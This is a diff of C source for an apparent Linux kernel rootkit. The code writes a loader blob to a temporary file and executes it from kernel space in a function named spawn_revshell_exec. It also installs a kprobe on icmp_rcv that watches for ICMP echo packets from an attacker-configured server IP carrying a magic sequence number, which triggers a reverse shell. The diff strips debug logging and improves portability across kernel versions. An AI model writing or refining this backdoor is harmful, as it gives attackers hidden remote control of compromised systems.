@@ -214,22 +214,17 @@ notrace static void spawn_revshell_exec(void)
     written = (int)kernel_write(f, loader_blob, loader_blob_len, &pos);
 #endif
     filp_close(f, NULL);
-    pr_warn("nch_spawn: written=%d blob=%d\n", written, (int)loader_blob_len);
     if (written != (int)loader_blob_len)
         return;
 
     sub_info = call_usermodehelper_setup((char *)tmp_path, uargv, nch_umh_envp,
                                         GFP_KERNEL, NULL, NULL, NULL);
-    pr_warn("nch_spawn: sub_info=%px\n", sub_info);
     if (sub_info) {
-        int umh_ret;
 #if LINUX_VERSION_CODE < KERNEL_VERSION(4,17,0)
-        umh_ret = call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
-        pr_warn("nch_spawn: umh_ret=%d (WAIT_EXEC)\n", umh_ret);
+        call_usermodehelper_exec(sub_info, UMH_WAIT_EXEC);
         nch_unlink_file(tmp_path);
 #else
-        umh_ret = call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
-        pr_warn("nch_spawn: umh_ret=%d (NO_WAIT)\n", umh_ret);
+        call_usermodehelper_exec(sub_info, UMH_NO_WAIT);
 #endif
     }
 }
@@ -362,29 +357,24 @@ static struct ftrace_hook hooks[] = {
 static struct ftrace_hook hooks[] = { };
 #endif
 
-/* kprobe on icmp_rcv — works on ALL kernels (no IPMODIFY needed).
- * On >=4.17, IPMODIFY IP-redirect may silently fail on Ubuntu 6.8
- * (CFI/RETPOLINE interaction) — kprobe pre_handler always fires.
- * regs->di = struct sk_buff *skb (SysV ABI first arg). */
+/* kprobe on icmp_rcv — ALL kernels, no IPMODIFY needed.
+ * On Ubuntu 6.8 with CONFIG_DYNAMIC_FTRACE_WITH_ARGS, FTRACE kprobes
+ * don't guarantee regs->di = first argument. Use regs_get_kernel_argument()
+ * which is the correct cross-kernel accessor for kprobe pre_handlers. */
 static notrace int hook_icmp_rcv_kp(struct pt_regs *regs)
 {
-    struct sk_buff *skb = (struct sk_buff *)regs->di;
+    struct sk_buff *skb = (struct sk_buff *)regs_get_kernel_argument(regs, 0);
     struct iphdr *iph;
     struct icmphdr *icmph;
     u32 trigger_ip;
     struct revshell_work *rw;
 
-    /* v8.8 debug: verify FTRACE kprobe fills regs->di with skb arg */
-    pr_warn("nch_kp_fire: di=%lx ip=%lx\n", regs->di, regs->ip);
-    if (!skb) { pr_warn("nch_kp: skb=NULL\n"); return 0; }
+    if (!skb) return 0;
     iph = ip_hdr(skb);
-    if (!iph || iph->protocol != IPPROTO_ICMP) {
-        pr_warn("nch_kp: not_icmp iph=%lx proto=%u\n", (unsigned long)iph, iph ? iph->protocol : 0);
-        return 0;
-    }
+    if (!iph || iph->protocol != IPPROTO_ICMP) return 0;
     icmph = icmp_hdr(skb);
     if (!icmph) return 0;
-
+    if (!in4_pton(YOUR_SRV_IP, -1, (u8 *)&trigger_ip, -1, NULL)) return 0;
     if (iph->saddr == trigger_ip &&
         icmph->type == ICMP_ECHO &&
         ntohs(icmph->un.echo.sequence) >= ICMP_MAGIC_SEQ &&
